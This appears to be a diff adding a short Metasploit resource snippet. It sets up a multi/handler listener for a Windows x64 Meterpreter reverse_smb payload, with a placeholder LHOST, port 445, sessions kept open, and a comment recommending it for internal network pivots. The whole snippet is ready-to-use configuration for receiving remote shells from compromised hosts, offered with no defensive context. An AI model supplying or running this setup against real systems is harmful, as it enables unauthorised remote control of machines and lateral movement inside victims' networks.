@@ -1,0 +1,10 @@
+# Meterpreter Reverse SMB (for specific scenarios)
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_smb   # Rare, use with caution
+set LHOST YOUR_IP
+set LPORT 445
+set ExitOnSession false
+# run -j
+
+# INSTRUCTIONS:
+# SMB reverse shells are uncommon but useful in specific internal pivots
